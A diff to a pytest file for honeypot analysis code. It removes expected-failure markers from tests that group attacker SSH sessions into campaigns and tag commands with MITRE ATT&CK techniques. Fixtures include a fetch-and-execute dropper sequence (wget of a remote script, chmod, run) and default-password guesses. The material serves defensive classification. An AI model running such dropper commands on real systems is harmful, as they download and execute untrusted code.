@@ -1,13 +1,5 @@
 """Spec for analysis/mitre.py and analysis/campaigns.py."""
-import importlib.util
-
 import pandas as pd
-import pytest
-
-CAMPAIGNS = pytest.mark.xfail(
-    importlib.util.find_spec("analysis.campaigns") is None, reason="analysis/campaigns.py is not written yet", raises=ImportError, strict=True)
-MITRE = pytest.mark.xfail(
-    importlib.util.find_spec("analysis.mitre") is None, reason="analysis/mitre.py is not written yet", raises=ImportError, strict=True)
 
 
 def sessions(*rows):
@@ -21,14 +13,12 @@ FAIL = [("root", "123456", False)]
 DROPPER = ["wget http://1.2.3.4/x.sh", "chmod +x x.sh", "./x.sh"]
 
 
-@CAMPAIGNS
 def test_normalize_masks_ip_url_numbers():
     from analysis.campaigns import normalize
     assert normalize("wget http://1.2.3.4/x.sh; chmod +x x.sh; ./x.sh 4444") == "wget <URL>; chmod +x x.sh; ./x.sh <N>"
     assert normalize("  PING   10.0.0.1 ") == "ping <IP>"
 
 
-@CAMPAIGNS
 def test_same_commands_different_ips_same_campaign():
     from analysis.campaigns import group
     other = ["wget http://5.6.7.8/x.sh", "chmod +x x.sh", "./x.sh"]
@@ -40,7 +30,6 @@ def test_same_commands_different_ips_same_campaign():
     assert row["sessions"] == 2 and row["ips"] == 2 and row["kind"] == "cmd"
 
 
-@CAMPAIGNS
 def test_different_hassh_different_campaign():
     from analysis.campaigns import group
     s, _ = group(sessions(("a", "203.0.113.1", "h1", "SSH-2.0-Go", DROPPER, FAIL),
@@ -48,14 +37,12 @@ def test_different_hassh_different_campaign():
     assert s.loc[0, "campaign_id"] != s.loc[1, "campaign_id"]
 
 
-@MITRE
 def test_techniques_for_dropper():
     from analysis import mitre
     assert mitre.techniques(["uname -a", "wget http://x/y", "chmod +x y"]) == ["T1082", "T1105", "T1222.002"]
     assert mitre.techniques(["ls"]) == []
 
 
-@CAMPAIGNS
 def test_login_only_session_has_campaign():
     from analysis.campaigns import group
     s, camps = group(sessions(("a", "203.0.113.1", "h1", "SSH-2.0-libssh", [], FAIL)))
@@ -63,7 +50,6 @@ def test_login_only_session_has_campaign():
     assert s.loc[0, "techniques"] == []  # login guessing is not tagged (2026-12-15)
 
 
-@CAMPAIGNS
 def test_shared_credential_lists():
     from analysis.campaigns import group
     creds = [("root", "admin", False), ("root", "1234", False)]
